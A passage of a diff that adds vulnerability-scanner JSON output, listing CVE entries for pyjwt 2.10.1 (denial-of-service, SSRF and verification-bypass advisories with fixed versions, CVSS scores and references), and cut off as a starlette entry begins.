+            "https://github.com/jpadilla/pyjwt/commit/af8181ca0bec5e6b372fbba9afbe23702b787ceb",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-pxh4-856f-4h89"
+          ],
+          "PublishedDate": "2026-10-22T15:48:04Z",
+          "LastModifiedDate": "2026-10-22T15:48:04Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-101917",
+          "VendorIDs": [
+            "GHSA-2gx3-rcp4-g85q"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-101917",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:57e1640feaabffd04c053fb25121d4f95254995e47ce5206084f1d74f6c4841c",
+          "Title": "pyjwt: PyJWT: Denial of Service via outbound request amplification on unknown key identifiers",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT get_signing_key_from_jwt is affected because unknown kid misses force refreshes without a negative cache or minimum refresh interval. This occurs when unauthenticated tokens repeatedly use the same unknown kid or varying kid values absent from the cached JWKS. As a result, each cache miss causes PyJWKClient to refresh the JWKS. Consequently, attacker traffic can amplify outbound requests to the configured JWKS endpoint. This issue is fixed in version 2.14.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-770"
+          ],
+          "VendorSeverity": {
+            "amazon": 3,
+            "azure": 2,
+            "ghsa": 2,
+            "nvd": 3,
+            "photon": 3,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 7.5
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-101917",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/ba4853a75fb9676362da17f67d0f64bd18afd4e1",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-2gx3-rcp4-g85q",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-101917",
+            "https://ubuntu.com/security/notices/USN-8934-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-101917"
+          ],
+          "PublishedDate": "2026-09-28T21:17:13.21Z",
+          "LastModifiedDate": "2026-10-07T21:01:01.01Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-101918",
+          "VendorIDs": [
+            "GHSA-42vr-xj54-vc7v"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.15.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-101918",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:2e6affb01b0111fd609944f712954ed2487b7a21211afb2f0969ba2131340a28",
+          "Title": "pyjwt: PyJWT: Denial of Service via deeply nested JSON token payload",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. From 2.0.0a1 until 2.15.0, PyJWT PyJWKClient.get_signing_key_from_jwt is affected because payload parser catches ValueError but not RecursionError. This occurs when an attacker-controlled recursively nested payload reaches json.loads. As a result, documented PyJWT exception handling does not contain the failure. Consequently, an unauthenticated request can raise an exception that may produce an HTTP 500 response. The advisory-defined affected implementation also includes jwt/api_jwt.py, verify_signature=False. This issue is fixed in version 2.15.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-248"
+          ],
+          "VendorSeverity": {
+            "amazon": 3,
+            "azure": 2,
+            "ghsa": 2,
+            "nvd": 3,
+            "photon": 3,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 7.5
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-101918",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/5fde08a6cf906aa7698de2d6391d88b73006b17b",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.15.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-42vr-xj54-vc7v",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-101918",
+            "https://ubuntu.com/security/notices/USN-8934-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-101918"
+          ],
+          "PublishedDate": "2026-09-28T21:17:13.41Z",
+          "LastModifiedDate": "2026-10-07T20:59:17.86Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102269",
+          "VendorIDs": [
+            "GHSA-hxm8-2xgr-2p9m"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102269",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:51fbea22517e92597a7104b104517a9486851f92596f38e6bc5d596d69ebcd5e",
+          "Title": "pyjwt: PyJWT: Token revocation bypass via non-canonical signature decoding",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT signature segment is affected because signature segment decoding accepts characters outside the canonical Base64URL representation. This occurs when non-Base64URL characters are appended to a valid compact JWS signature segment. As a result, base64url_decode produces the same signature bytes for different serialized segments. Consequently, raw-token revocation checks can fail to recognize an equivalent modified token. This issue is fixed in version 2.14.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-180"
+          ],
+          "VendorSeverity": {
+            "amazon": 3,
+            "azure": 2,
+            "ghsa": 2,
+            "nvd": 2,
+            "photon": 2,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+              "V3Score": 4.8
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N",
+              "V3Score": 5.4
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+              "V3Score": 4.8
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-102269",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/e6f48401001609a8f99e71fcaf355fb895d508a8",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-hxm8-2xgr-2p9m",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102269",
+            "https://ubuntu.com/security/notices/USN-9177-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102269"
+          ],
+          "PublishedDate": "2026-09-28T21:17:14.773Z",
+          "LastModifiedDate": "2026-10-06T18:54:08.46Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102270",
+          "VendorIDs": [
+            "GHSA-jwrc-g2q2-pq5p"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102270",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:bf3c8c8310f7034f595e797b9999fbe682f698e8c5dc4a9951a482a0ab1c7295",
+          "Title": "pyjwt: pyjwt: Denial of Service via regular expression backtracking in is_pem_format",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT is_pem_format is affected because lazy PEM regular expression backtracks extensively. This occurs when a certificate-like input contains repeated BEGIN markers without a matching END marker. As a result, is_pem_format performs unbounded backtracking while searching for a PEM end marker. Consequently, an attacker can cause intensive CPU consumption. This issue is fixed in version 2.14.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-1333"
+          ],
+          "VendorSeverity": {
+            "amazon": 3,
+            "azure": 2,
+            "ghsa": 2,
+            "nvd": 2,
+            "photon": 2,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 4.4
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 4.9
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 4.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-102270",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/8b4e233a22206b34ec1186e912e75c0b2396ac07",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-jwrc-g2q2-pq5p",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102270",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102270"
+          ],
+          "PublishedDate": "2026-09-28T21:17:14.943Z",
+          "LastModifiedDate": "2026-10-06T18:46:19.343Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102274",
+          "VendorIDs": [
+            "GHSA-w6j9-cwv2-h6wq"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102274",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:d2e45a9e5ff692fc66cacb91f9927f1fecc96e21c150b2b09c694142fc7322a5",
+          "Title": "pyjwt: pyjwt: Denial of Service via malformed RSA key in JWK set",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. From 2.9.0 until 2.14.0, PyJWKSet does not catch the plain ValueError raised for malformed RSA JWK components by RSAAlgorithm.from_jwk in  jwt/api_jwk.py. This occurs when a JWK Set contains a malformed RSA key alongside otherwise usable keys. As a result, one malformed member aborts construction of the entire PyJWKSet. Consequently, applications can experience authentication failures or request-level denial of service. This issue is fixed in version 2.14.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-755"
+          ],
+          "VendorSeverity": {
+            "amazon": 3,
+            "azure": 2,
+            "ghsa": 2,
+            "nvd": 3,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 5.9
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 7.5
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 5.9
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-102274",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/8915570a0bfda9f0ff0e34e7fb09bdb9d71580cf",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-w6j9-cwv2-h6wq",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102274",
+            "https://ubuntu.com/security/notices/USN-8934-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102274"
+          ],
+          "PublishedDate": "2026-09-28T21:17:15.677Z",
+          "LastModifiedDate": "2026-10-06T18:25:21.003Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102275",
+          "VendorIDs": [
+            "GHSA-x33g-cr3x-6449"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.15.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102275",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:313f6bf2a7c564e8b9c343f32489170ebd583ad2dfc613c20ce795dbf34513ca",
+          "Title": "pyjwt: PyJWT: Token verification bypass via mismatched OKP key components",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. From 2.1.0 until 2.15.0, PyJWT OKPAlgorithm.from_jwk in  jwt/algorithms.py is affected because private-JWK import path does not compare the public key derived from d with x. This occurs when an OKP private JWK supplies non-corresponding x and d components. As a result, identity derived from x can differ from operations performed with d. Consequently, if an integration also accepts private key parameters from a proof header without rejecting them, an attacker may use a stolen sender-constrained token without the legitimate private key. This issue is fixed in version 2.15.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-345",
+            "CWE-348"
+          ],
+          "VendorSeverity": {
+            "amazon": 3,
+            "azure": 2,
+            "ghsa": 2,
+            "nvd": 3,
+            "photon": 3,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:H/A:N",
+              "V3Score": 6.5
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:H/A:N",
+              "V3Score": 8.2
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:H/A:N",
+              "V3Score": 6.5
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-102275",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/3cd9ceec33ced359decbad75b413ad668ae6332c",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.15.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-x33g-cr3x-6449",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102275",
+            "https://ubuntu.com/security/notices/USN-8934-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102275"
+          ],
+          "PublishedDate": "2026-09-28T21:17:15.857Z",
+          "LastModifiedDate": "2026-10-06T18:17:51.113Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-48522",
+          "VendorIDs": [
+            "GHSA-993g-76c3-p5m4"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.13.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-48522",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:39dbba28bac2309cda3037ba2d19580930e0b2fd29218f20483911f84c99903c",
+          "Title": "python-pyjwt: PyJWT: Server-Side Request Forgery (SSRF) via uncontrolled URL fetching in PyJWKClient",
+          "Description": "PyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient passes its uri argument directly to urllib.request.urlopen() which uses Python stdlib's default OpenerDirector registering HTTPHandler, HTTPSHandler, FTPHandler, FileHandler, and DataHandler. There is currently no documented option to restrict which schemes PyJWKClient will fetch. If an application's jku URL ingestion path accepts attacker-influenced URLs (e.g., from JWT header, configuration file, OAuth flow parameter), the attacker can cause PyJWKClient to read arbitrary local files via file:// (SSRF on local filesystem), cause PyJWKClient to attempt FTP / data-URI fetches (broader SSRF surface), or forge tokens that PyJWT verifies as valid. The library does not directly return non-HTTP(S) URI contents to the attacker; the chained \"plant a JWKS to forge tokens\" scenario described in the original report requires additional application-layer flaws (attacker write access to a filesystem path, untrusted jku derivation) that this fix does not address. This vulnerability is fixed in 2.13.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-441",
+            "CWE-918"
+          ],
+          "VendorSeverity": {
+            "amazon": 2,
+            "azure": 2,
+            "ghsa": 2,
+            "photon": 2,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:L/A:N",
+              "V3Score": 4.2
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:L/A:N",
+              "V3Score": 4.2
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-48522",
+            "https://github.com/github/advisory-database/pull/8521",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/95791b1759b8aa4f2203575d344d5c78564cdc81",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-993g-76c3-p5m4",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/pyjwt/PYSEC-2026-175.yaml",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-48522",
+            "https://ubuntu.com/security/notices/USN-8823-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-48522"
+          ],
+          "PublishedDate": "2026-05-28T16:16:29.15Z",
+          "LastModifiedDate": "2026-10-26T13:10:00.14Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-48523",
+          "VendorIDs": [
+            "GHSA-jq35-7prp-9v3f"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.13.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-48523",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:d704d195ee630d25f6b999ae6c60d6abfff68265e5892c46817d45ab713174e4",
+          "Title": "python-pyjwt: PyJWT: Verifier-side algorithm bypass leads to unauthorized information access",
+          "Description": "PyJWT is a JSON Web Token implementation in Python. From 2.9.0 to 2.12.1, there is a verifier-side algorithm allow-list bypass when jwt.decode() or jwt.decode_complete() are called with a PyJWK key. The token header alg is checked against the caller-supplied algorithms allow-list, but signature verification is performed with the algorithm bound to the PyJWK object instead of the header algorithm. An attacker who controls a registered JWK/JWKS private key can sign with a disallowed algorithm, advertise an allowed algorithm in the JWT header, and still be accepted. The issue affects the documented PyJWKClient.get_signing_key_from_jwt(...) flow. This vulnerability is fixed in 2.13.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-347"
+          ],
+          "VendorSeverity": {
+            "ghsa": 2,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N",
+              "V3Score": 5.4
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N",
+              "V3Score": 5.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-48523",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/95791b1759b8aa4f2203575d344d5c78564cdc81",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-jq35-7prp-9v3f",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/pyjwt/PYSEC-2026-176.yaml",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-48523",
+            "https://ubuntu.com/security/notices/USN-8823-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-48523"
+          ],
+          "PublishedDate": "2026-05-28T16:16:29.28Z",
+          "LastModifiedDate": "2026-10-25T23:10:00.167Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-48525",
+          "VendorIDs": [
+            "GHSA-w7vc-732c-9m39"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.13.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-48525",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:7ce6ae42232f5aa74c1efea1d95bddcfabf8b778802d1d6b6426983c646ed553",
+          "Title": "python-pyjwt: PyJWT: Denial of Service via processing of crafted detached JWS tokens",
+          "Description": "PyJWT is a JSON Web Token implementation in Python. From 2.8.0 to 2.12.1, when verifying detached JWS tokens using the unencoded-payload option (\"b64\": false, RFC 7797), PyJWT performs Base64URL decoding of the compact-serialization payload segment before enforcing the detached-payload rules. For b64=false, PyJWT later discards that decoded payload and replaces it with the caller-provided detached_payload. In practice, this turns the middle segment into an attacker-controlled “work amplifier”: a remote client can supply an arbitrarily large Base64URL payload segment that forces CPU work + memory allocations even if the signature is invalid. This creates an unauthenticated DoS vector against any endpoint that verifies detached JWS using PyJWT. This vulnerability is fixed in 2.13.0.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-400"
+          ],
+          "VendorSeverity": {
+            "amazon": 2,
+            "azure": 2,
+            "ghsa": 2,
+            "photon": 2,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-48525",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-w7vc-732c-9m39",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/pyjwt/PYSEC-2026-178.yaml",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-48525",
+            "https://ubuntu.com/security/notices/USN-8823-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-48525"
+          ],
+          "PublishedDate": "2026-05-28T16:16:29.533Z",
+          "LastModifiedDate": "2026-10-25T23:10:00.167Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-48524",
+          "VendorIDs": [
+            "GHSA-fhv5-28vv-h8m8"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.13.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-48524",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:bb1ddda3e55678a356f9fae2bd72335db7b581d82c1c653623317795a6ee8c28",
+          "Title": "python-pyjwt: PyJWT: Denial of Service via unverified JSON Web Token key IDs",
+          "Description": "PyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient.get_signing_key() forces a fresh HTTP request to the JWKS endpoint for every JWT with an unknown kid value, with no rate limiting. Since kid comes from the unverified token header, an attacker can trigger unlimited outbound requests. The vulnerability surfaces only when a JWKS fetch fails; an attacker can attempt to provoke that with sustained unknown-kid traffic, but the outcome depends on upstream JWKS-endpoint behavior (rate limiting, transient errors) which is beyond the attacker's control. This vulnerability is fixed in 2.13.0.",
+          "Severity": "LOW",
+          "CweIDs": [
+            "CWE-460",
+            "CWE-755"
+          ],
+          "VendorSeverity": {
+            "azure": 1,
+            "ghsa": 1,
+            "photon": 1,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 3.7
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 5.9
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-48524",
+            "https://github.com/github/advisory-database/pull/8522",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-fhv5-28vv-h8m8",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/pyjwt/PYSEC-2026-177.yaml",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-48524",
+            "https://ubuntu.com/security/notices/USN-8823-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-48524"
+          ],
+          "PublishedDate": "2026-05-28T16:16:29.403Z",
+          "LastModifiedDate": "2026-10-26T13:10:00.14Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2025-62727",
+          "VendorIDs": [
+            "GHSA-7f5h-v6xp-fcq8"
+          ],
+          "PkgID": "starlette@0.41.3",
+          "PkgName": "starlette",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/starlette@0.41.3",
